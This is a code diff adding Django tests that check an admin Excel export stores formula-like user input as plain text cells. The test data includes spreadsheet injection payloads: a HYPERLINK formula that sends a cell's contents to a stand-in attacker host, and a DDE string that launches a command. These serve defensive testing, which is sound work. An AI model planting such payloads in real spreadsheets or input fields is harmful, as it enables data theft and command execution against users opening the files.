@@ -636,3 +636,202 @@ class Admin2ExcelExportTests(TestCase):
             worksheet.freeze_panes,
             "A6",
         )
+
+    # =========================================================
+    # TEXT CELLS / FORMULA PROTECTION (JAAGO-027)
+    # =========================================================
+
+    FORMULA_LIKE = [
+        "=1+1",
+        '=HYPERLINK("http://attacker.invalid/?x="&B1,"Click")',
+        "+1",
+        "-negative start",
+        "@SUM(A1)",
+        "\tTabbed text",
+        "=",
+        "-",
+        "Normal instruction",
+    ]
+
+    def export_with_instructions(self, instructions):
+        today = timezone.localdate()
+
+        for offset, text in enumerate(instructions):
+            self.create_assignment(
+                assignment_date=today - timedelta(days=offset),
+                instruction=text,
+            )
+
+        response = self.client.get(
+            "/api/admin2/assignments/export-excel/?all=true"
+        )
+
+        self.assertEqual(response.status_code, 200)
+
+        return self.get_worksheet(response)
+
+    def data_cells(self, worksheet):
+        return [
+            cell
+            for row in worksheet.iter_rows(min_row=6)
+            for cell in row
+            if cell.value is not None
+        ]
+
+    def test_formula_like_text_is_exported_exactly_as_entered(self):
+        worksheet = self.export_with_instructions(self.FORMULA_LIKE)
+
+        headers = [cell.value for cell in worksheet[5]]
+        column = headers.index("Instruction") + 1
+
+        exported = [
+            worksheet.cell(row=row, column=column).value
+            for row in range(6, 6 + len(self.FORMULA_LIKE))
+        ]
+
+        # Rows are exported in the view's own order; compare as sets of
+        # exact strings so any added apostrophe or change is detected.
+        self.assertCountEqual(exported, self.FORMULA_LIKE)
+
+    def test_no_exported_cell_is_a_formula(self):
+        worksheet = self.export_with_instructions(self.FORMULA_LIKE)
+
+        cells = self.data_cells(worksheet)
+        self.assertTrue(cells)
+
+        formulas = [
+            cell.coordinate
+            for row in worksheet.iter_rows()
+            for cell in row
+            if cell.data_type == "f"
+        ]
+
+        self.assertEqual(formulas, [])
+
+    def test_strings_are_stored_as_text_cells(self):
+        worksheet = self.export_with_instructions(self.FORMULA_LIKE)
+
+        string_cells = [
+            cell
+            for cell in self.data_cells(worksheet)
+            if isinstance(cell.value, str)
+        ]
+
+        self.assertTrue(string_cells)
+
+        for cell in string_cells:
+            self.assertEqual(
+                cell.data_type,
+                "s",
+                f"{cell.coordinate} is not a text cell",
+            )
+
+    def test_equals_prefixed_text_is_stored_as_text_not_formula(self):
+        formula_text = '=HYPERLINK("http://attacker.invalid/?x="&B1,"Click")'
+
+        worksheet = self.export_with_instructions([formula_text])
+
+        headers = [cell.value for cell in worksheet[5]]
+        cell = worksheet.cell(
+            row=6,
+            column=headers.index("Instruction") + 1,
+        )
+
+        self.assertEqual(cell.value, formula_text)
+        self.assertEqual(cell.data_type, "s")
+        self.assertNotEqual(cell.data_type, "f")
+
+    def test_formula_like_volunteer_name_is_exported_as_text(self):
+        self.volunteer.name = "=cmd|' /C calc'!A0"
+        self.volunteer.save(update_fields=["name"])
+        self.create_assignment()
+
+        response = self.client.get(
+            "/api/admin2/assignments/export-excel/"
+        )
+
+        worksheet = self.get_worksheet(response)
+        headers = [cell.value for cell in worksheet[5]]
+        cell = worksheet.cell(
+            row=6,
+            column=headers.index("Volunteer Name") + 1,
+        )
+
+        self.assertEqual(cell.value, "=cmd|' /C calc'!A0")
+        self.assertEqual(cell.data_type, "s")
+
+    def test_append_text_row_keeps_values_and_leaves_non_strings_alone(self):
+        from datetime import date
+
+        from openpyxl import Workbook
+
+        from .views import append_text_row
+
+        # (value, expected openpyxl data_type); None is not stored at all.
+        cases = [
+            ("=1+1", "s"),
+            ("+1", "s"),
+            ("-", "s"),
+            ("-x", "s"),
+            ("@x", "s"),
+            ("\tx", "s"),
+            ("\rx", "s"),
+            ("plain", "s"),
+            (5, "n"),
+            (2.5, "n"),
+            (None, "n"),
+            (True, "b"),
+            (date(2026, 12, 7), "d"),
+        ]
+
+        worksheet = Workbook().active
+
+        append_text_row(worksheet, [value for value, _ in cases])
+
+        for column, (original, expected_type) in enumerate(cases, start=1):
+            cell = worksheet.cell(row=1, column=column)
+
+            with self.subTest(column=column, value=original):
+                # In-memory cell only (not a save/reload round trip).
+                self.assertEqual(cell.value, original)
+                self.assertEqual(cell.data_type, expected_type)
+
+        self.assertNotIn(
+            "f",
+            [
+                worksheet.cell(row=1, column=column).data_type
+                for column in range(1, len(cases) + 1)
+            ],
+        )
+
+    def test_carriage_return_text_is_a_text_cell_after_save_and_reload(self):
+        # XML parsers normalise a literal carriage return to a line feed, and
+        # openpyxl only keeps it if the XML writer escapes it. That is not
+        # guaranteed, so this test checks what must hold either way: the cell
+        # is text, is not a formula, and the text is unchanged apart from
+        # CR/CRLF being read back as LF. The exact-CR case is not asserted.
+        worksheet = self.export_with_instructions(["\rCarriage return text"])
+
+        headers = [cell.value for cell in worksheet[5]]
+        cell = worksheet.cell(
+            row=6,
+            column=headers.index("Instruction") + 1,
+        )
+
+        self.assertEqual(cell.data_type, "s")
+        self.assertEqual(
+            cell.value.replace("\r\n", "\n").replace("\r", "\n"),
+            "\nCarriage return text",
+        )
+
+    def test_placeholder_dash_is_text_without_apostrophe(self):
+        worksheet = self.export_with_instructions(["-"])
+
+        headers = [cell.value for cell in worksheet[5]]
+        cell = worksheet.cell(
+            row=6,
+            column=headers.index("Instruction") + 1,
+        )
+
+        self.assertEqual(cell.value, "-")
+        self.assertEqual(cell.data_type, "s")
